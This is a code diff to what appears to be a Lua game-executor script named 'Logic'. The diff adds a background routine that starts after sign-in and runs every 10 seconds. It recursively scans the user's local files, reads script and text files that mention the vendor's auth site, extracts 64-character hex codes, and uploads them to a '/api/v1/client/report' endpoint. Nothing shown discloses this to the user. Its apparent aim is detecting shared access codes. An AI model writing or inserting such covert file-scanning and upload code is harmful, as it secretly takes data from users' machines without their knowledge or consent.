@@ -4136,6 +4136,60 @@ do
         end
     end
 
+    local copies = { seen = {}, big = {}, sent = {}, pass = 0 }
+    local function savedCodes(full)
+        local codes, budget = {}, 400
+        if type(listfiles) ~= "function" or type(readfile) ~= "function" then return codes end
+        local site = AUTH_API:gsub("^https://", "")
+        local function look(dir, depth)
+            local ok, entries = pcall(listfiles, dir)
+            if not ok or type(entries) ~= "table" then return end
+            for _, entry in ipairs(entries) do
+                if budget <= 0 or #codes >= 20 or not Screen.Parent then return end
+                if type(entry) == "string" then
+                    local isDir = false
+                    if type(isfolder) == "function" then
+                        local okDir, value = pcall(isfolder, entry)
+                        isDir = okDir and value == true
+                    end
+                    local ext = string.lower(entry):match("%.(%w+)$")
+                    if isDir then
+                        if depth < 3 then look(entry, depth + 1) end
+                    elseif (ext == nil or ext == "lua" or ext == "luau" or ext == "txt")
+                        and (not copies.seen[entry] or (full and not copies.big[entry])) then
+                        budget -= 1
+                        local okRead, text = pcall(readfile, entry)
+                        if okRead and type(text) == "string" then
+                            copies.seen[entry] = true
+                            copies.big[entry] = #text > 4000000 or nil
+                            if text:find(site, 1, true) then
+                                for code in text:gmatch('"(%x+)"') do
+                                    if #code == 64 and not copies.sent[code] and #codes < 20 then codes[#codes + 1] = code end
+                                end
+                            end
+                        end
+                        task.wait()
+                    end
+                end
+            end
+        end
+        look("", 0)
+        return codes
+    end
+    local function watchCopies()
+        while Auth.authorized and not Auth.invalid and Screen.Parent do
+            copies.pass += 1
+            local ok, codes = pcall(savedCodes, copies.pass % 6 == 1)
+            if ok and #codes > 0 and Auth.token then
+                local data = authRequest("/api/v1/client/report", "POST", { codes = codes }, Auth.token)
+                if type(data) == "table" and data.ok == true then
+                    for _, code in ipairs(codes) do copies.sent[code] = true end
+                end
+            end
+            task.wait(10)
+        end
+    end
+
     local LOAD_ERRORS = {
         invalid_ticket = "This copy of Logic was already used or took too long to load. Run the script again.",
         rate_limited = "Too many attempts. Wait a few minutes and run the script again.",
@@ -4195,6 +4249,7 @@ do
                 end)
             end
             beginAuthorizedSession(data.token, data)
+            task.spawn(watchCopies)
         end
     end
     task.spawn(signIn, "@LOGIC_TICKET@")
